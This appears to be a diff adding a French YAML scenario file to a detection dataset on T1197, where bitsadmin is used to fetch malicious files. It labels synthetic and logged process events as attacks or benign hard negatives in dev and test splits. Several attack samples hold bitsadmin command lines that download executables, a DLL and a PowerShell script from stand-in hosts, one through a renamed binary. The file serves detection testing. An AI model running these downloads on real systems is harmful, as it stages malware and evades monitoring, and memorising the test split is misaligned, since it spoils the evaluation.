@@ -1,0 +1,178 @@
+# Scénario annoté. source: otrf ou sigmahq = vrai événement ; synthetic = exemple écrit pour le projet.
+id: t1197_bitsadmin
+technique: T1197
+name: Téléchargement par bitsadmin
+description: Un attaquant utilise bitsadmin.exe, un outil normal de Windows, pour télécharger un fichier malveillant depuis Internet vers un dossier de l'utilisateur ou un dossier public.
+examples:
+- id: t1197_bitsadmin-dev-a1
+  split: dev
+  kind: attack
+  source: otrf
+  note: 'Vraie attaque : fichier téléchargé et enregistré en script PowerShell dans Temp.'
+  file: defense_evasion/host/cmd_bitsadmin_download_psh_script.zip
+  match: /transfer /Download
+- id: t1197_bitsadmin-dev-a2
+  split: dev
+  kind: attack
+  source: synthetic
+  note: Programme téléchargé depuis une adresse IP vers un dossier public.
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: bitsadmin /transfer maj /download /priority high http://203.0.113.10/outil.exe C:\Users\Public\outil.exe
+    ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1197_bitsadmin-dev-a3
+  split: dev
+  kind: attack
+  source: synthetic
+  note: Même but avec /addfile, sans /transfer, en majuscules.
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: BITSADMIN.EXE /addfile job1 https://example.net/a.dll C:\ProgramData\a.dll
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1197_bitsadmin-dev-a4
+  split: dev
+  kind: attack
+  source: synthetic
+  note: Fichier .txt enregistré en script .ps1.
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: bitsadmin.exe /rawreturn /transfer getfile http://example.net/p.txt C:\Users\a.martin\AppData\Roaming\p.ps1
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1197_bitsadmin-dev-n1
+  split: dev
+  kind: hard_negative
+  source: synthetic
+  note: L'administrateur liste les transferts en cours.
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: bitsadmin /list /allusers
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1197_bitsadmin-dev-n2
+  split: dev
+  kind: hard_negative
+  source: synthetic
+  note: Lecture de l'état d'un transfert.
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: bitsadmin /info job1 /verbose
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1197_bitsadmin-dev-n3
+  split: dev
+  kind: hard_negative
+  source: synthetic
+  note: Vrai téléchargement, mais depuis le serveur interne de déploiement.
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: bitsadmin /transfer inventaire /download /priority normal http://deploy.corp.local/agents/inventaire.msi C:\Windows\Temp\inventaire.msi
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
+- id: t1197_bitsadmin-dev-n4
+  split: dev
+  kind: hard_negative
+  source: synthetic
+  note: Vidage de la file de transferts.
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: bitsadmin /reset
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1197_bitsadmin-test-a1
+  split: test
+  kind: attack
+  source: sigmahq
+  note: 'Vraie exécution : DLL demandée à une adresse IP.'
+  file: proc_creation_win_bitsadmin_download_direct_ip/99c840f2-2012-46fd-9141-c761987550ef.json
+  match: /transfer
+- id: t1197_bitsadmin-test-a2
+  split: test
+  kind: attack
+  source: sigmahq
+  note: 'Vraie exécution : page demandée à un site externe.'
+  file: proc_creation_win_bitsadmin_download/d059842b-6b9d-4ed1-b5c3-5b89143c6ede.json
+  match: /transfer
+- id: t1197_bitsadmin-test-a3
+  split: test
+  kind: attack
+  source: sigmahq
+  note: 'Vraie exécution : DLL demandée à GitHub, vers Temp.'
+  file: proc_creation_win_bitsadmin_download_susp_extensions/5b80a791-ad9b-4b75-bcc1-ad4e1e89c200.json
+  match: /transfer
+- id: t1197_bitsadmin-test-a4
+  split: test
+  kind: attack
+  source: synthetic
+  note: 'bitsadmin copié sous un autre nom : seul OriginalFileName le trahit.'
+  event:
+    Image: C:\Users\Public\svc.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: svc.exe /transfer upd http://198.51.100.7/x.exe C:\Users\Public\x.exe
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1197_bitsadmin-test-n1
+  split: test
+  kind: hard_negative
+  source: synthetic
+  note: Suivi des transferts.
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: bitsadmin /monitor /refresh 5
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1197_bitsadmin-test-n2
+  split: test
+  kind: hard_negative
+  source: synthetic
+  note: Affichage de la version.
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: bitsadmin /util /version
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1197_bitsadmin-test-n3
+  split: test
+  kind: hard_negative
+  source: synthetic
+  note: Envoi d'un rapport vers un serveur interne.
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: bitsadmin /transfer export /upload /priority normal http://sauvegarde.corp.local/in/rapport.zip D:\Exports\rapport.zip
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\svc_backup
+    IntegrityLevel: High
+- id: t1197_bitsadmin-test-n4
+  split: test
+  kind: hard_negative
+  source: synthetic
+  note: Pilote téléchargé depuis le serveur interne.
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: bitsadmin /transfer pilotes /download /priority foreground http://deploy.corp.local/pilotes/imprimante.cab C:\Windows\Temp\imprimante.cab
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
